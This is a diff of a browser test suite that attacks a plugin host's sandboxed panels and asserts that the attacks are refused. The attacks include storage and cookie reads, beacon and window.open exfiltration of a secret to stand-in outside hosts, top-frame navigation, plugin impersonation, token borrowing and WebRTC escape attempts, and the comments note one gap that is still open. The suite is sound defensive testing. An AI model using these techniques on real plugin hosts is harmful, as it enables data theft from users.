@@ -1,7 +1,7 @@
-// Browser attack tests for plugin host v2 (bd/specs/plugin-host-v2.md, "Browser attack tests"). Each
-// panel is installed with consent into a real BdPluginHost (test/bdPluginTestCommands.ts) and loaded
-// by PluginFrame, once as srcdoc and once as a multi-file frame. An attack counts as failed only when
-// the panel saw it refused and no server it aimed at logged anything from it.
+// Browser attack tests for plugin host v2 (bd/specs/plugin-host-v2.md, "Browser attack tests"), run in
+// Chromium only. Each panel is installed into a real BdPluginHost and loaded by PluginFrame, as one
+// HTML file and with its script in a second file. An attack fails only when the panel saw it refused
+// and no server it aimed at logged anything from it.
 import { describe, expect, it, vi } from "vite-plus/test";
 import { commands } from "vite-plus/test/browser";
 
@@ -9,8 +9,8 @@ import { type Fixture, type Panels, mountPanels, startFixture } from "../../../t
 import type { EgressEvent, FixtureInfo, FixturePlugins } from "../../../test/bdPluginTestCommands";
 import { isRecord } from "./protocol";
 
-type Delivery = "srcdoc" | "frame";
-const DELIVERIES: ReadonlyArray<Delivery> = ["srcdoc", "frame"];
+type Layout = "single-file" | "multi-file";
+const LAYOUTS: ReadonlyArray<Layout> = ["single-file", "multi-file"];
 const SECRET = "bd-attack-secret-7f3a";
 const ALLOWED = "https://allowed.example";
 const UNDECLARED = "https://undeclared.example";
@@ -71,18 +71,18 @@ const manifest = (id: string, fields: Readonly<Record<string, unknown>>) =>
     ...fields,
   });
 
-/** One panel. As a frame its script is a second file, so the panel has a folder of its own. */
+/** One panel, its script inline or in a second file the policy lets it load from its own folder. */
 function panel(
   fixture: FixtureInfo,
   id: string,
-  delivery: Delivery,
+  layout: Layout,
   attack: string,
   options: { readonly head?: string; readonly fields?: Readonly<Record<string, unknown>> } = {},
 ): FixturePlugins {
   const script = `${prelude(fixture)}\n${attack}`;
   const head = options.head ?? "";
   const files: Record<string, string> =
-    delivery === "srcdoc"
+    layout === "single-file"
       ? { "index.html": `<!doctype html><head>${head}</head><body><script>${script}</script>` }
       : {
           "index.html": `<!doctype html><head>${head}</head><body><script src="panel.js"></script>`,
@@ -151,7 +151,7 @@ async function fenced(fixture: Fixture) {
   return events;
 }
 
-describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
+describe.each(LAYOUTS)("a version 2 panel as a %s page", (layout) => {
   it("1. cannot read the app's storage, cookies or documents", async () => {
     localStorage.setItem("bd-attack", SECRET);
     sessionStorage.setItem("bd-attack", SECRET);
@@ -168,7 +168,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "reader",
-        delivery,
+        layout,
         `
         attempt("localStorage", () => localStorage.getItem("bd-attack"));
         attempt("sessionStorage", () => sessionStorage.getItem("bd-attack"));
@@ -204,7 +204,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "caller",
-        delivery,
+        layout,
         `
         const xhr = (url) => new Promise((resolve, reject) => {
           const request = new XMLHttpRequest();
@@ -270,7 +270,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "loader",
-        delivery,
+        layout,
         `
         for (const base of [OUTSIDE, APP]) {
           const image = new Image();
@@ -320,7 +320,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
   it("4. resource hints reach no outside host before a later request does", async () => {
     await using fixture = await startFixture();
     await fixture.install(
-      panel(fixture, "hinter", delivery, `report("parsed", { ok: true, value: null });`, {
+      panel(fixture, "hinter", layout, `report("parsed", { ok: true, value: null });`, {
         head: ["prefetch", "preconnect", "dns-prefetch"]
           .map((rel) => `<link rel="${rel}" href="${fixture.outsideOrigin}/${rel}">`)
           .join(""),
@@ -337,7 +337,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "opener",
-        delivery,
+        layout,
         `
         attempt("sendBeacon", () => navigator.sendBeacon(OUTSIDE + "/beacon", SECRET));
         attempt("window.open", () => window.open(OUTSIDE + "/open?d=" + SECRET) === null ? "blocked" : "opened");
@@ -386,7 +386,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "climber",
-        delivery,
+        layout,
         `
         attempt("top.location", () => { top.location = OUTSIDE + "/top?d=" + SECRET; });
         attempt("top.location.replace", () => top.location.replace(OUTSIDE + "/replace"));
@@ -415,7 +415,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
   ] as const)("7. cannot navigate itself out %s, and is closed for trying", async (_, how) => {
     await using fixture = await startFixture();
     await fixture.install(
-      panel(fixture, "leaver", delivery, "attack" in how ? how.attack : "", {
+      panel(fixture, "leaver", layout, "attack" in how ? how.attack : "", {
         head:
           "refresh" in how
             ? `<meta http-equiv="refresh" content="0;url=${fixture.outsideOrigin}/refresh?d=${SECRET}">`
@@ -428,29 +428,59 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
     expect(stray(await fixture.take(), ["leaver"])).toEqual([]);
   });
 
-  it("8. WebRTC reaches an outside STUN server, so a panel without network gets no message text", async () => {
+  it("8. has no WebRTC of its own, and a panel without network still gets no message text", async () => {
     await using fixture = await startFixture();
     const permissions = ["events:thread", "events:content"];
-    const listen = `
-      (async () => {
-        const connection = new RTCPeerConnection({ iceServers: [{ urls: STUN }] });
-        connection.createDataChannel("out");
-        await connection.setLocalDescription(await connection.createOffer());
-      })().catch(() => {});
-      report("ready", { ok: true, value: null });
+    const reach = `
+      attempt("own constructors", () => [typeof RTCPeerConnection, typeof webkitRTCPeerConnection].join());
+      attempt("own connection", () => new RTCPeerConnection({ iceServers: [{ urls: STUN }] }));
+      const blank = document.createElement("iframe");
+      document.body.append(blank);
+      attempt("blank child", () => typeof blank.contentWindow.RTCPeerConnection);
+      const child = document.createElement("iframe");
+      addEventListener("message", (event) => {
+        if (event.source === child.contentWindow) report("srcdoc child", { ok: true, value: event.data });
+      });
+      child.srcdoc = "<script>parent.postMessage(typeof RTCPeerConnection, '*')<\\/script>";
+      document.body.append(child);
+      try {
+        const worker = new Worker(URL.createObjectURL(new Blob(["postMessage(typeof RTCPeerConnection)"])));
+        worker.onmessage = (event) => report("worker", { ok: true, value: event.data });
+        worker.onerror = () => report("worker", { ok: false, error: "error" });
+      } catch (error) {
+        report("worker", { ok: false, error: describeError(error) });
+      }
     `;
     await fixture.install({
-      ...panel(fixture, "quiet", delivery, listen, { fields: { permissions } }),
-      ...panel(fixture, "connected", delivery, `report("ready", { ok: true, value: null });`, {
+      ...panel(fixture, "quiet", layout, reach, { fields: { permissions } }),
+      ...panel(fixture, "connected", layout, `report("ready", { ok: true, value: null });`, {
         fields: { permissions, network: [ALLOWED] },
       }),
     });
     await using panels = await mountPanels(fixture, ["quiet", "connected"]);
-    await settled(panels, "quiet", ["ready"]);
+    const results = await settled(panels, "quiet", [
+      "own constructors",
+      "own connection",
+      "blank child",
+      "srcdoc child",
+      "worker",
+    ]);
     await settled(panels, "connected", ["ready"]);
-    // Known open (bd/specs/plugin-host-v2.md, "Not safe yet"): no browser setting a page can apply
-    // stops this, so the bridge keeps message text from every panel that has no network origins.
-    await fixture.heard("stun");
+    expect(results["own constructors"]).toEqual({ ok: true, value: "undefined,undefined" });
+    expect(results["own connection"]).toEqual({ ok: false, error: "ReferenceError" });
+    expect(results["blank child"]).toEqual({ ok: false, error: "SecurityError" });
+    expect(results.worker).toEqual({ ok: false, error: "error" });
+    expect(attacker(panels).violations("quiet")).toContainEqual({
+      violation: "worker-src",
+      blocked: "blob",
+    });
+    // Open: a srcdoc child has its own constructor. Only the connection allowlist stops it, and only
+    // in Chromium (bd/specs/plugin-host-v2.md, "WebRTC"); using it here would kill this renderer.
+    expect(results["srcdoc child"]).toEqual({ ok: true, value: "function" });
+    expect(stray(await fenced(fixture), ["quiet", "connected"])).toEqual([]);
+
+    // Firefox and Safari leave that child open, so the bridge keeps message text from every panel
+    // that has no network origins.
     panels.bridge.emit("message:sent", (content) => ({
       threadId: "thread-1",
       ...(content ? { text: SECRET } : {}),
@@ -474,7 +504,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       ...panel(
         fixture,
         "intruder",
-        delivery,
+        layout,
         `
         const asVictim = { pluginId: "victim" };
         parent.postMessage(command("ready", "plugin:ready", asVictim, asVictim), "*");
@@ -488,11 +518,11 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       ...panel(
         fixture,
         "neighbour",
-        delivery,
+        layout,
         `parent.postMessage(command("read", "storage:get", { key: "secret", pluginId: "victim" }, { pluginId: "victim" }), "*");`,
         { fields: { permissions: ["storage"] } },
       ),
-      ...panel(fixture, "victim", delivery, "", {
+      ...panel(fixture, "victim", layout, "", {
         fields: { permissions: ["storage", "prompt:inject"] },
       }),
     });
@@ -567,7 +597,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       ...panel(
         fixture,
         "borrower",
-        delivery,
+        layout,
         `
         addEventListener("message", (event) => {
           if (event.source !== parent || !event.data || !event.data.targets) return;
@@ -593,14 +623,12 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
     // and a frame panel's own token (in its URL) opens only its own folder.
     const victimToken = (await panels.api.mintFrame("victim")).token;
     const targets = [frameUrl("victim", victimToken)];
-    const ownToken =
-      delivery === "frame"
-        ? /\/api\/bd-plugin-frames\/borrower\/([^/]+)\//.exec(
-            document.querySelector<HTMLIFrameElement>('iframe[data-bd-plugin-frame="borrower"]')
-              ?.srcdoc ?? "",
-          )?.[1]
-        : undefined;
-    if (ownToken !== undefined) targets.push(frameUrl("victim", ownToken));
+    const ownToken = /\/api\/bd-plugin-frames\/borrower\/([^/]+)\//.exec(
+      document.querySelector<HTMLIFrameElement>('iframe[data-bd-plugin-frame="borrower"]')
+        ?.srcdoc ?? "",
+    )?.[1];
+    expect(ownToken).toBeDefined();
+    targets.push(frameUrl("victim", ownToken ?? ""));
     await fixture.take();
     panels.jailOf("borrower")?.postMessage({ targets }, "*");
     const results = await settled(panels, "borrower", [
@@ -615,8 +643,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
 
     // The same paths asked with no policy in the way: the server is the second wall.
     expect(await fixture.status(framePath("victim", victimToken))).toBe(200);
-    if (ownToken !== undefined)
-      expect(await fixture.status(framePath("victim", ownToken))).toBe(404);
+    expect(await fixture.status(framePath("victim", ownToken ?? ""))).toBe(404);
     await panels.api.revokeFrame(victimToken);
     expect(await fixture.status(framePath("victim", victimToken))).toBe(404);
     const expiring = (await panels.api.mintFrame("victim")).token;
@@ -632,7 +659,7 @@ describe.each(DELIVERIES)("a version 2 panel delivered as %s", (delivery) => {
       panel(
         fixture,
         "connected",
-        delivery,
+        layout,
         `
         settle("declared", fetch(${JSON.stringify(`${ALLOWED}/x`)}).then((response) => response.text()));
         settle("undeclared", fetch(${JSON.stringify(`${UNDECLARED}/x`)}).then((response) => response.text()));
